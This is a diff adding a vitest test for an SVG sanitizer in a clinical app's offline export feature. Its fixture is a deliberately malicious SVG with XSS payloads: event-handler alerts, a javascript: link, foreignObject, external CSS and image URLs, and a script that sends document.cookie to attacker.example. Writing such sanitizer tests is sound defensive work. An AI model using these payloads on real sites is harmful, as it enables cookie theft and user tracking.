@@ -5,7 +5,10 @@ import userEvent from '@testing-library/user-event'
 import { WIDGET_RUNTIME_VERSION } from '@clinmesh/contracts/artifacts'
 import type { SessionContext } from '@clinmesh/contracts/his'
 import { afterEach, describe, expect, it, vi } from 'vitest'
-import { buildOfflineStandaloneHtml } from './artifact-export.ts'
+import {
+  buildOfflineStandaloneHtml,
+  sanitizeSvgForStandaloneExport,
+} from './artifact-export.ts'
 import { ArtifactPanel } from './artifact-panel.tsx'
 import { GenerativeWidgetCard } from './generative-widget.tsx'
 import {
@@ -738,5 +741,31 @@ describe('Slice B frontend: runtime protocol, LRU pool, offline export, widgets,
     expect(handoff.draft).toContain('演示文稿')
     expect(handoff.draft).not.toContain('open-artifact')
     expect(handoff.presentationEnabled).toBe(true)
+  })
+
+  it('sanitizes standalone SVG exports by stripping scripts, foreignObject, event handlers, and external URLs', () => {
+    const maliciousSvg = `
+      <svg viewBox="0 0 200 120" onload="alert(1)">
+        <defs><linearGradient id="g1"><stop offset="0%" stop-color="#0f766e" /></linearGradient></defs>
+        <style>@import url('https://attacker.example/evil.css'); .bar { fill: url(#g1); background: url(https://attacker.example/leak.png); }</style>
+        <script>fetch('https://attacker.example/exfil?c=' + document.cookie)</script>
+        <foreignObject width="100" height="50"><body xmlns="http://www.w3.org/1999/xhtml"><img src="https://attacker.example/x.png" onerror="alert(2)" /></body></foreignObject>
+        <a href="javascript:alert(3)"><rect class="bar" x="10" y="10" width="80" height="40" onclick="alert(4)" /></a>
+        <image href="https://attacker.example/track.png" width="10" height="10" />
+        <use xlink:href="https://attacker.example/external.svg#icon" />
+        <text x="10" y="90">WBC 趋势</text>
+      </svg>
+    `
+    const safeSvg = sanitizeSvgForStandaloneExport(maliciousSvg)
+    expect(safeSvg).toContain('xmlns="http://www.w3.org/2000/svg"')
+    expect(safeSvg).toContain('WBC 趋势')
+    expect(safeSvg).toContain('url(#g1)')
+    expect(safeSvg).not.toContain('<script')
+    expect(safeSvg).not.toContain('foreignObject')
+    expect(safeSvg).not.toContain('onload')
+    expect(safeSvg).not.toContain('onclick')
+    expect(safeSvg).not.toContain('javascript:')
+    expect(safeSvg).not.toContain('attacker.example')
+    expect(safeSvg).not.toContain('@import')
   })
 })
